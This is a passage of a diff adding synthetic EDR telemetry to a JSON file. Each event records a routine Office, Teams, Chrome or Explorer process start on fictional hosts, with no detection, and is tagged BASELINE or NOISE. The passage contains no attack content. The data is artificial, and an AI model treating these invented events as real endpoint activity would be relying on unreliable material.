+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004168",
+      "timestamp": "2026-12-23T00:53:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 20902,
+        "ppid": 610,
+        "name": "teams.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-006927",
+      "timestamp": "2026-12-23T02:29:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 15624,
+        "ppid": 735,
+        "name": "outlook.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-002723",
+      "timestamp": "2026-12-23T03:06:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 44240,
+        "ppid": 745,
+        "name": "chrome.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-003951",
+      "timestamp": "2026-12-23T05:11:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 1404,
+        "ppid": 247,
+        "name": "chrome.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-002750",
+      "timestamp": "2026-12-23T06:15:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 57086,
+        "ppid": 384,
+        "name": "excel.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001218",
+      "timestamp": "2026-12-23T08:27:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 3224,
+        "ppid": 423,
+        "name": "teams.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004748",
+      "timestamp": "2026-12-23T08:57:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 45651,
+        "ppid": 760,
+        "name": "explorer.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000701",
+      "timestamp": "2026-12-23T09:16:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 41381,
+        "ppid": 794,
+        "name": "teams.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-007797",
+      "timestamp": "2026-12-23T09:42:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 4858,
+        "ppid": 329,
+        "name": "explorer.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-003914",
+      "timestamp": "2026-12-23T09:49:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 10157,
+        "ppid": 271,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-009677",
+      "timestamp": "2026-12-23T10:15:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 32873,
+        "ppid": 356,
+        "name": "excel.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-008324",
+      "timestamp": "2026-12-23T10:16:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 41052,
+        "ppid": 407,
+        "name": "outlook.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000145",
+      "timestamp": "2026-12-23T10:33:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 45070,
+        "ppid": 564,
+        "name": "teams.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000086",
+      "timestamp": "2026-12-23T11:26:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 30162,
+        "ppid": 279,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-007402",
+      "timestamp": "2026-12-23T11:42:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 45860,
+        "ppid": 255,
+        "name": "explorer.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000885",
+      "timestamp": "2026-12-23T12:12:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 29226,
+        "ppid": 997,
+        "name": "explorer.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-001322",
+      "timestamp": "2026-12-23T12:27:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 38773,
+        "ppid": 591,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000481",
+      "timestamp": "2026-12-23T12:36:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 18469,
+        "ppid": 333,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000046",
+      "timestamp": "2026-12-23T12:59:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 51768,
+        "ppid": 439,
+        "name": "chrome.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-002330",
+      "timestamp": "2026-12-23T13:06:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 48052,
+        "ppid": 815,
+        "name": "chrome.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-007301",
+      "timestamp": "2026-12-23T13:31:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 33445,
+        "ppid": 175,
+        "name": "teams.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-003898",
+      "timestamp": "2026-12-23T13:48:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 29872,
+        "ppid": 83,
+        "name": "teams.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-008004",
+      "timestamp": "2026-12-23T14:00:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 30504,
+        "ppid": 558,
+        "name": "outlook.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-009483",
+      "timestamp": "2026-12-23T14:11:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 23292,
+        "ppid": 338,
+        "name": "teams.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000944",
+      "timestamp": "2026-12-23T15:16:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 57923,
+        "ppid": 714,
+        "name": "outlook.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001280",
+      "timestamp": "2026-12-23T15:44:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 37675,
+        "ppid": 292,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004204",
+      "timestamp": "2026-12-23T15:46:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 53798,
+        "ppid": 452,
+        "name": "explorer.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-007914",
+      "timestamp": "2026-12-23T15:52:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 32658,
+        "ppid": 856,
+        "name": "excel.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-001877",
+      "timestamp": "2026-12-23T16:22:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 34749,
+        "ppid": 237,
+        "name": "chrome.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-006373",
+      "timestamp": "2026-12-23T16:57:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 55857,
+        "ppid": 219,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-006710",
+      "timestamp": "2026-12-23T16:59:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 14132,
+        "ppid": 139,
+        "name": "excel.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000339",
+      "timestamp": "2026-12-23T17:46:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 19843,
+        "ppid": 762,
+        "name": "excel.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000510",
+      "timestamp": "2026-12-23T17:55:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 32106,
+        "ppid": 99,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-002304",
+      "timestamp": "2026-12-23T18:24:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 15281,
+        "ppid": 349,
+        "name": "teams.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-009597",
+      "timestamp": "2026-12-23T18:25:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 12629,
+        "ppid": 333,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001317",
+      "timestamp": "2026-12-23T18:47:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 18035,
+        "ppid": 937,
+        "name": "explorer.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001960",
+      "timestamp": "2026-12-23T21:05:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 23872,
+        "ppid": 72,
+        "name": "excel.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004421",
+      "timestamp": "2026-12-23T21:48:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 38660,
+        "ppid": 241,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001115",
+      "timestamp": "2026-12-24T00:34:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 26856,
+        "ppid": 979,
+        "name": "outlook.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-001926",
+      "timestamp": "2026-12-24T00:48:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 50738,
+        "ppid": 6,
+        "name": "excel.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-000759",
+      "timestamp": "2026-12-24T03:02:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 37793,
+        "ppid": 399,
+        "name": "chrome.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004943",
+      "timestamp": "2026-12-24T03:03:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-007",
+        "ip": "10.1.12.31",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 21549,
+        "ppid": 241,
+        "name": "chrome.exe",
+        "user": "alice",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-000775",
+      "timestamp": "2026-12-24T03:20:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 25734,
+        "ppid": 699,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-007100",
+      "timestamp": "2026-12-24T04:54:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 56867,
+        "ppid": 809,
+        "name": "explorer.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "NOISE"
+      }
+    },
+    {
+      "event_id": "EDR-007979",
+      "timestamp": "2026-12-24T06:04:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 57237,
+        "ppid": 153,
+        "name": "excel.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-003611",
+      "timestamp": "2026-12-24T06:50:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 56484,
+        "ppid": 801,
+        "name": "excel.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-005829",
+      "timestamp": "2026-12-24T08:00:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 27657,
+        "ppid": 900,
+        "name": "excel.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-003649",
+      "timestamp": "2026-12-24T09:16:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-BACKUP-01",
+        "ip": "10.1.100.10",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 6864,
+        "ppid": 178,
+        "name": "excel.exe",
+        "user": "admin-backup",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-004682",
+      "timestamp": "2026-12-24T09:27:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "SRV-DEPLOY-01",
+        "ip": "10.1.100.20",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 27980,
+        "ppid": 584,
+        "name": "outlook.exe",
+        "user": "svc-deploy",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
+    {
+      "event_id": "EDR-005650",
+      "timestamp": "2026-12-24T09:46:00.000Z",
+      "event_type": "process_start",
+      "host": {
+        "hostname": "WS-014",
+        "ip": "10.1.14.52",
+        "os": "Windows 10 Enterprise",
+        "agent_version": "5.2.1"
+      },
+      "process": {
+        "pid": 44517,
+        "ppid": 729,
+        "name": "chrome.exe",
+        "user": "bob",
+        "integrity_level": "medium"
+      },
+      "detection": {
+        "rule": null,
+        "severity": null,
+        "action": "allowed"
+      },
+      "metadata": {
+        "synthetic": true,
+        "synthetic_label": "BASELINE"
+      }
+    },
